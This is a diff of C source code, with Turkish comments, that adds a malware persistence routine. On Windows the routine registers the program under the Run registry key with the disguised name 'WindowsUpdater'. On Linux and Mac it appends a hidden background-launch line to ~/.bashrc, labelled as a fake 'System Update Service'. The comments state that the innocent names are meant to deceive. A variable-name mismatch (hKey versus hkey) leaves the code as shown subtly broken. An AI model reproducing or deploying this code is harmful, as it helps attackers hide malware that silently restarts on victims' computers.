@@ -71,12 +71,12 @@ void platform_sleep_ms(unsigned int milliseconds)
 #endif
 }
    
-int platform_install_persistence(){
+int platform_install_persistence(void){
   #ifdef _WIN32
 
   /* Windows Kalıcılık: Registry (Kayıt Defteri) yöntemi */
   char path[MAX_PATH];
-  HKEY hkey;
+  HKEY hKey;
   
   // 1. Kendi çalışan dosyamızın yolunu bul
   if(GetModuleFileName(NULL,path,MAX_PATH) == 0){
@@ -84,11 +84,48 @@ int platform_install_persistence(){
   }
   // 2. Windows'un başlangıç (Run) anahtarını aç
   const char *run_key = "Software\\Microsoft\\Windows\\CurrentVersion\\Run";
-  if(RegOpenKeyExA(HKEY_CURRENT_USER, run_key, 0,KEY_SET_VALUE, &hkey) != ERROR_SUCCESS)
+  if(RegOpenKeyExA(HKEY_CURRENT_USER, run_key, 0,KEY_SET_VALUE, &hkey) != ERROR_SUCCESS){
+    return -1;
+  }
 
+  // 3. Kendimizi "WindowsUpdater" gibi masum bir isimle oraya ekle
+  if (RegSetValueExA(hKey, "WindowsUpdater", 0, REG_SZ, (const BYTE*)path, strlen(path) + 1) != ERROR_SUCCESS) {
+        RegCloseKey(hKey);
+        return -1;
+    }
+   
+  RegCloseKey(hKey);
+  return 0; // Başarılı!
+ 
 
+  #else
+  /* Linux/Mac Kalıcılık: Cron job */
+  /* 1. Çalışma yolunu al */
+  char path[1024];
+  ssize_t len = readlink("/proc/self/exe", path, sizeof(path) - 1);
+  if (len == -1) {
+        return -1; // Yolu bulamadık
+    }
+    path[len] = '\0';
+    
+    // Home dizinini bul (Kullanıcının klasörü)
+    const char *home = getenv("HOME");
+    if (!home) return -1; 
 
+    char bashrc_path[512];
+    snprintf(bashrc_path, sizeof(bashrc_path), "%s/.bashrc", home);
 
+    // bashrc dosyasını append (ekleme) modunda aç
+    FILE *fp = fopen(bashrc_path, "a");
+    if (!fp) return -1;
+    
+     // Arka planda çalışması için komutu yaz
+    fprintf(fp, "\n# System Update Service\n");
+    fprintf(fp, "nohup %s >/dev/null 2>&1 &\n", path);
+    fclose(fp);
+
+    return 0; // Başarılı!
+    
   #endif
 
 }
